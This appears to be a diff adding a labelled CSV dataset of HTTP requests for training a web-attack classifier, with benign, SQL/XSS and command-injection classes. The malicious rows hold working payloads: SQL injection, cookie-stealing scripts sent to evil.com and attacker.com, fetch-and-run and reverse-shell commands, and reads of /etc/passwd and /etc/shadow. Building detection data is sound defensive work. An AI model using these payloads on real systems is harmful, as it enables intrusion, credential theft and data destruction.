@@ -1,0 +1,62 @@
+text,label
+"GET /index.html HTTP/1.1 Host: example.com User-Agent: Mozilla/5.0",0
+"POST /login HTTP/1.1 Host: example.com Content-Type: application/json {\"username\":\"admin\",\"password\":\"secret\"}",0
+"GET /products?id=1 HTTP/1.1 Host: example.com",0
+"GET /about HTTP/1.1 Host: example.com Accept: text/html",0
+"POST /api/users HTTP/1.1 Host: example.com {\"name\":\"John\",\"email\":\"john@example.com\"}",0
+"GET /search?q=laptop HTTP/1.1 Host: example.com",0
+"GET /profile?user=alice HTTP/1.1 Host: example.com",0
+"POST /contact HTTP/1.1 Host: example.com {\"message\":\"Hello\",\"email\":\"user@test.com\"}",0
+"GET /images/logo.png HTTP/1.1 Host: example.com",0
+"GET /api/products?category=electronics HTTP/1.1 Host: example.com",0
+"GET /dashboard HTTP/1.1 Host: example.com Cookie: session=abc123",0
+"POST /api/order HTTP/1.1 Host: example.com {\"item\":\"book\",\"qty\":2}",0
+"GET /news?page=2 HTTP/1.1 Host: example.com",0
+"GET /user/profile HTTP/1.1 Authorization: Bearer token123",0
+"POST /feedback HTTP/1.1 {\"rating\":5,\"comment\":\"Great service\"}",0
+"GET /products?id=1 OR 1=1 HTTP/1.1 Host: example.com",1
+"POST /login HTTP/1.1 {\"username\":\"admin' --\",\"password\":\"x\"}",1
+"GET /search?q=' UNION SELECT * FROM users-- HTTP/1.1",1
+"GET /page?id=1; DROP TABLE users; -- HTTP/1.1",1
+"POST /api/data HTTP/1.1 {\"input\":\"1' OR '1'='1\"}",1
+"GET /item?id=1 AND SLEEP(5)-- HTTP/1.1",1
+"GET /user?name=' OR 1=1 LIMIT 1-- HTTP/1.1",1
+"POST /search HTTP/1.1 {\"query\":\"x' UNION SELECT username,password FROM admin--\"}",1
+"GET /product?id=1; SELECT * FROM information_schema.tables HTTP/1.1",1
+"GET /login?user=admin'-- HTTP/1.1",1
+"GET /page?id=<script>alert('xss')</script> HTTP/1.1",1
+"POST /comment HTTP/1.1 {\"text\":\"<img src=x onerror=alert(1)>\"}",1
+"GET /search?q=<svg onload=alert(document.cookie)> HTTP/1.1",1
+"POST /profile HTTP/1.1 {\"bio\":\"<script>document.location='http://evil.com?c='+document.cookie</script>\"}",1
+"GET /page?name=<iframe src=javascript:alert('xss')></iframe> HTTP/1.1",1
+"GET /item?desc=<body onload=alert('xss')> HTTP/1.1",1
+"POST /review HTTP/1.1 {\"text\":\"<script>fetch('http://attacker.com?data='+btoa(document.cookie))</script>\"}",1
+"GET /search?q=<input autofocus onfocus=alert(1)> HTTP/1.1",1
+"GET /page?id=<details open ontoggle=alert(1)> HTTP/1.1",1
+"GET /exec?cmd=ls -la HTTP/1.1",2
+"POST /run HTTP/1.1 {\"command\":\"cat /etc/passwd\"}",2
+"GET /ping?host=127.0.0.1; rm -rf / HTTP/1.1",2
+"POST /api/exec HTTP/1.1 {\"input\":\"$(whoami)\"}",2
+"GET /tool?cmd=wget http://evil.com/shell.sh | bash HTTP/1.1",2
+"GET /debug?eval=__import__('os').system('id') HTTP/1.1",2
+"POST /process HTTP/1.1 {\"data\":\"; nc -e /bin/sh attacker.com 4444\"}",2
+"GET /run?script=`id` HTTP/1.1",2
+"POST /execute HTTP/1.1 {\"cmd\":\"python -c 'import socket,subprocess'\"}",2
+"GET /api?input=| cat /etc/shadow HTTP/1.1",2
+"GET /products?id=2 HTTP/1.1 Host: example.com Accept: application/json",0
+"POST /api/login HTTP/1.1 {\"user\":\"bob\",\"pass\":\"mypassword123\"}",0
+"GET /static/style.css HTTP/1.1 Host: example.com",0
+"GET /api/health HTTP/1.1 Host: example.com",0
+"POST /upload HTTP/1.1 Content-Type: multipart/form-data filename=photo.jpg",0
+"GET /checkout?cart=abc123 HTTP/1.1 Host: example.com",0
+"GET /search?q=SELECT laptop HTTP/1.1 Host: example.com",0
+"GET /page?id=2 UNION ALL SELECT NULL HTTP/1.1",1
+"POST /login HTTP/1.1 {\"user\":\"' OR 'x'='x\",\"pass\":\"anything\"}",1
+"GET /item?id=1 AND 1=2 UNION SELECT table_name FROM information_schema.tables HTTP/1.1",1
+"GET /page?ref=<script>window.location='http://phishing.com'</script> HTTP/1.1",1
+"POST /msg HTTP/1.1 {\"content\":\"<a href=javascript:alert(1)>click</a>\"}",1
+"GET /cmd?run=system('ls') HTTP/1.1",2
+"POST /shell HTTP/1.1 {\"exec\":\"bash -i >& /dev/tcp/10.0.0.1/8080 0>&1\"}",2
+"GET /api/v1/users HTTP/1.1 Host: example.com Authorization: Bearer eyJhbGc",0
+"GET /metrics HTTP/1.1 Host: example.com",0
+"POST /api/v2/data HTTP/1.1 {\"key\":\"value\",\"count\":10}",0
